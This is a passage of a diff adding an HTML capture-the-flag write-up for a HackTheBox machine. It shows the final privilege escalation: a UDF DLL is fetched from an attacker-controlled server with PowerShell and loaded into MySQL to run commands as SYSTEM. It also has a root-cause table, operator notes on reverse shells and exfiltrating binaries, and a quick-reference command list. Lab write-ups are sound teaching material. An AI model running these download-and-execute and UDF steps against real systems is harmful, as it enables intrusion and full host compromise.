+      <rect x="470" y="12" width="180" height="56" rx="8" fill="var(--bg-code)" stroke="var(--t-green)" stroke-width="2"/>
+      <text x="560" y="37" text-anchor="middle" fill="var(--text-dark)" font-weight="700">sys_eval()</text>
+      <text x="560" y="56" text-anchor="middle" fill="var(--t-green)" font-weight="700">= NT AUTHORITY\SYSTEM</text>
+      <!-- blocked arrow -->
+      <line x1="164" y1="67" x2="462" y2="120" stroke="var(--t-red)" stroke-width="2" stroke-dasharray="6 5"/>
+      <text x="300" y="78" text-anchor="middle" fill="var(--t-red)" font-weight="700">✕ secure_file_priv = NULL</text>
+      <!-- allowed arrow -->
+      <line x1="164" y1="223" x2="462" y2="170" stroke="var(--t-green)" stroke-width="2.5" marker-end="url(#ah)"/>
+      <text x="300" y="232" text-anchor="middle" fill="var(--t-green)" font-weight="700">✓ plain file write</text>
+      <!-- load arrow -->
+      <line x1="560" y1="96" x2="560" y2="70" stroke="var(--text-dark)" stroke-width="2" marker-end="url(#ah)"/>
+      <text x="625" y="88" text-anchor="middle" fill="var(--text-mid)">CREATE FUNCTION</text>
+      <defs><marker id="ah" markerWidth="9" markerHeight="9" refX="7" refY="3.2" orient="auto"><path d="M0,0 L8,3.2 L0,6.4 Z" fill="var(--text-dark)"/></marker></defs>
+    </svg>
+    <figcaption style="font-size:.78rem;color:var(--text-mid);text-align:center;margin-top:.5rem;"><code>secure_file_priv</code> only closes the SQL door. The plugin directory is still writable through the ordinary filesystem — so we drop the DLL that way.</figcaption>
+  </figure>
+
+  <p>So we stage the UDF the firewall-friendly way — a precompiled <code>lib_mysqludf_sys_64.dll</code>, fetched straight into the plugin directory from our <code>:8000</code> server (Defender let it through untouched):</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">drop the DLL via the OS, not via SQL</span>
+    </div>
+    <div class="term-body"><span class="pd">PS&gt; </span><span class="pc">$dst = "C:\MySQL\lib\plugin\lib_mysqludf_sys_64.dll"</span>
+<span class="pd">PS&gt; </span><span class="pc">(New-Object Net.WebClient).DownloadFile("http://&lt;VPN-IP&gt;:8000/lib_mysqludf_sys_64.dll", $dst)</span>
+<span class="pd">PS&gt; </span><span class="pc">(Get-Item $dst).Length</span>
+<span class="po">7168</span></div>
+  </div>
+
+  <p>Register the function as root and call it. <code>sys_eval</code> returns the command's stdout <em>inline</em> in the result set — far cleaner than <code>sys_exec</code>, which only returns an exit code and leaves you fighting with output redirection:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">CREATE FUNCTION → run as SYSTEM → root.txt</span>
+    </div>
+    <div class="term-body"><span class="pd">PS&gt; </span><span class="pc">mysql.exe -u root -pHTB@irw4ys_DB!2026 -e `
+     "CREATE FUNCTION sys_eval RETURNS STRING SONAME 'lib_mysqludf_sys_64.dll';
+      SELECT sys_eval('whoami');
+      SELECT sys_eval('cmd /c type C:\\\\Users\\\\Administrator\\\\Desktop\\\\root.txt');"</span>
+<span class="po">sys_eval('whoami')
+</span><span class="pg">nt authority\system</span><span class="po">
+sys_eval('cmd /c type ...root.txt')
+</span><span class="pg">dbe96bee…</span><span class="po">   &lt;-- root.txt</span></div>
+  </div>
+
+  <div class="alert alert-warn"><strong>Escaping gotcha.</strong> MySQL treats <code>\</code> as an escape character <em>inside string literals</em>, so a Windows path in a <code>sys_eval('...')</code> argument needs its backslashes <strong>doubled</strong> (<code>C:\\Users\\...</code>) — otherwise <code>\U</code>, <code>\A</code>, <code>\D</code> collapse, the path silently breaks, and <code>type</code> hands you a <code>NULL</code>. (The example above shows four backslashes because PowerShell eats one layer before MySQL sees two.) That one mistake cost me a confusing "it ran, exit code 1, but the file is empty" detour before I switched to <code>sys_eval</code> and doubled the slashes.</div>
+
+  <h2>Why it worked</h2>
+
+  <table class="st">
+    <tr><th>Stage</th><th>Root cause</th></tr>
+    <tr><td>→ serial leak</td><td>Unauthenticated <code>/api/status</code> returns device identity while the pages redirect to login — inconsistent authz on the API vs the UI (CWE-306)</td></tr>
+    <tr><td>→ DeviceHub / RDP</td><td>Login secret is a predictable function of a leaked serial, and the same password is reused for the panel, the device and the OS account (CWE-330 / CWE-798)</td></tr>
+    <tr><td>→ kiosk breakout</td><td>Kiosk lockdown doesn't contain a child browser; a crash dialog's link + the native file-open dialog reach <code>cmd.exe</code> (CWE-693 — protection mechanism failure)</td></tr>
+    <tr><td>→ MySQL root</td><td>Cleartext root credential in a world-readable maintenance script under <code>ProgramData</code> (CWE-312 / CWE-522)</td></tr>
+    <tr><td>→ SYSTEM</td><td><code>mysqld</code> runs as LocalSystem and the plugin directory is writable by Authenticated Users, so a UDF DLL is dropped via the OS and <code>secure_file_priv=NULL</code> is bypassed (CWE-732 — incorrect permission assignment)</td></tr>
+  </table>
+
+  <h2>Operator notes — from macOS</h2>
+
+  <ul>
+    <li><strong>The firewall eats your netcat.</strong> macOS's application firewall is per-binary. Your reverse shell silently never connects even though the HTTP cradle fetch is logged — because <code>python3</code> (your delivery server) is trusted and <code>nc</code> isn't. Catch under the same <code>python3</code>: a tiny <code>select()</code> socket bridge in a tmux window.</li>
+    <li><strong>Driving an RDP GUI.</strong> <code>sdl-freerdp</code> <code>+clipboard</code> Mac→Windows sync is unreliable — <code>Ctrl+V</code> pastes the stale Windows clipboard. Type with an AppleScript key-code sender instead, and re-launch buried windows cleanly rather than Alt-Tab roulette.</li>
+    <li><strong>Exfil binaries with <code>UploadData</code>, not <code>UploadFile</code>.</strong> The latter sends multipart/form-data and corrupts the PE. For .NET decompilation, <code>ilspycmd</code> needs <code>DOTNET_ROOT=…/Cellar/dotnet/&lt;ver&gt;/libexec</code> and an isolated copy of the DLL (its <code>*.deps.json</code> trips the parser).</li>
+    <li><strong><code>sys_eval</code> &gt; <code>sys_exec</code>.</strong> <code>sys_eval</code> returns stdout inline; <code>sys_exec</code> returns only an exit code. And double every backslash in the command string — MySQL unescapes string literals.</li>
+    <li><strong>Don't chase the shiny dead ends.</strong> The decompiled <code>CreateProcessAsUser</code> token-stealer and the writable <code>mysqld.exe</code> both look like privesc — but the service you can't restart and the token you can only steal from your own session go nowhere. The boring cleartext root password in <code>ProgramData</code> is the intended path.</li>
+  </ul>
+
+  <h2>Key commands</h2>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">quick reference</span>
+    </div>
+    <div class="term-body"><span class="pco"># 1. leak the serial → craft the DeviceHub login → RDP as KioskUser</span>
+<span class="pc">curl -sk https://&lt;IP&gt;:8443/api/status            # serial NX-SR-2024-0042</span>
+<span class="pc">xfreerdp /v:&lt;IP&gt; /u:KioskUser /p:'K!0sk2026#' +clipboard</span>
+
+<span class="pco"># 2. kiosk breakout: Scanner page → power off mid-scan → crash dialog</span>
+<span class="pco">#    → link opens Edge → Ctrl+O → type C:\Windows\System32\cmd.exe → Open</span>
+<span class="pc">type C:\Users\KioskUser\Desktop\user.txt</span>
+
+<span class="pco"># 3. harvest creds: app source → replica account; ProgramData → root</span>
+<span class="pc">type "C:\Program Files\HTB Airways\Kiosk\...\database\index.ts"   # kiosk_app (dead end)</span>
+<span class="pc">type "C:\ProgramData\HTB Airways\refresh-dates.bat"              # root / HTB@irw4ys_DB!2026</span>
+
+<span class="pco"># 4. UDF privesc — drop DLL via OS (secure_file_priv=NULL bypass) → SYSTEM</span>
+<span class="pc">iwr http://&lt;VPN&gt;:8000/lib_mysqludf_sys_64.dll -OutFile C:\MySQL\lib\plugin\lib_mysqludf_sys_64.dll</span>
+<span class="pc">mysql -u root -pHTB@irw4ys_DB!2026 -e "CREATE FUNCTION sys_eval RETURNS STRING SONAME 'lib_mysqludf_sys_64.dll';"</span>
+<span class="pc">mysql -u root -pHTB@irw4ys_DB!2026 -e "SELECT sys_eval('cmd /c type C:\\Users\\Administrator\\Desktop\\root.txt');"</span></div>
+  </div>
+
+</div>
+<div class="htb-cta">
+  <a href="https://app.hackthebox.com/users/332355" target="_blank" rel="noopener">
+    <svg viewBox="0 0 24 24"><polygon points="12 2 22 8.5 22 15.5 12 22 2 15.5 2 8.5"/><line x1="12" y1="22" x2="12" y2="15.5"/><polyline points="22 8.5 12 15.5 2 8.5"/></svg>
+    <span><span class="l-t">HackTheBox</span><span class="l-s">My HTB profile &amp; more boxes</span></span>
+    <span class="l-x">↗</span>
+  </a>
+  <a href="https://github.com/s-markakis" target="_blank" rel="noopener">
+    <svg viewBox="0 0 24 24"><path d="M9 19c-5 1.5-5-2.5-7-3m14 6v-3.87a3.37 3.37 0 0 0-.94-2.61c3.14-.35 6.44-1.54 6.44-7A5.44 5.44 0 0 0 20 4.77 5.07 5.07 0 0 0 19.91 1S18.73.65 16 2.48a13.38 13.38 0 0 0-7 0C6.27.65 5.09 1 5.09 1A5.07 5.07 0 0 0 5 4.77a5.44 5.44 0 0 0-1.5 3.78c0 5.42 3.3 6.61 6.44 7A3.37 3.37 0 0 0 9 18.13V22"/></svg>
+    <span><span class="l-t">GitHub</span><span class="l-s">Open-source security &amp; automation tools</span></span>
+    <span class="l-x">↗</span>
+  </a>
+</div>
+<footer>
+  <span>© 2026 <a href="https://s-markakis.github.io/index.html">S. Markakis</a></span>
+  <span><a href="https://s-markakis.github.io/blog.html">← All posts</a></span>
+</footer>
+
+<script src="../js/i18n.js" defer></script>
+<script src="../js/nav.js" defer></script>
+<script src="../js/writeup-sidebar.js" defer></script>
+<script src="../js/writeup-enhance.js" defer></script>
+</body>
+</html>
